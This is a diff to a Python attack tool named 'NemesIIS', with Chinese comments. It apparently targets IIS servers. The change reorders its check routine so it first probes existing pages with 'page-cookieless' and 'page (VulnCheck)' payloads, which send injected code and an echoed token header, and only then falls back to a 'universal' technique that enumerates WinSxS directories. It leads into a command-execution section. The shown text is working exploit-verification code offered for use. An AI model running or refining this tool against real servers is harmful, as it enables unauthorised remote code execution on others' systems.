@@ -455,14 +455,11 @@ class NemesIIS:
 
     # -- check -------------------------------------------------------------
     def check(self, prefer_arch=None):
-        """完整检测：universal -> page-cookieless -> page"""
-        # Step 1: universal (bdziyi 风格：X-Marker 响应头)
-        if self.resolve(prefer_arch):
-            return True
-        # Step 2: probe pages + page-cookieless / page
+        """完整检测：page-cookieless -> page -> universal (回退)"""
+        # Step 1: 先探测现有页面，尝试 page-cookieless / page（成功率最高）
         page = self.probe_pages()
         if page:
-            eprint("[*] 页面探测发现: %s，尝试 page-cookieless" % page)
+            eprint("[*] 页面探测发现: %s，优先尝试 page-cookieless" % page)
             self.found_page = page
             token = "%032x" % random.getrandbits(128)
             nonce = "%08x" % random.randint(0, 0xffffffff)
@@ -472,7 +469,7 @@ class NemesIIS:
                 + LQ + TOKEN_HEADER + RQ + ")  'token",
                 "r.End",
             ]
-            # 注意：page-cookieless 把 token 放在 X-NT 头，服务端回显到 body
+            # page-cookieless：把 token 放在 X-NT 头，服务端回显到 body
             status, body_text, hdrs = self.send(
                 self.build_page_cookieless(body, "", nonce, page),
                 headers={TOKEN_HEADER: token}
@@ -483,7 +480,7 @@ class NemesIIS:
                     self._resolved = True
                     self.found_technique = "page-cookieless"
                     return True
-            # Step 3: page (VulnCheck)
+            # page (VulnCheck 技术)
             eprint("[*] 尝试 page (VulnCheck)")
             nonce = "%08x" % random.randint(0, 0xffffffff)
             status, body_text, hdrs = self.send(
@@ -496,6 +493,12 @@ class NemesIIS:
                     self._resolved = True
                     self.found_technique = "page"
                     return True
+
+        # Step 2: 所有页面都没命中，回退 universal（枚举 WinSxS 目录）
+        eprint("[*] 页面探测无可用落点，回退 universal（枚举 WinSxS 目录）")
+        if self.resolve(prefer_arch):
+            return True
+
         return False
 
     # -- exec（带回显） ----------------------------------------------------
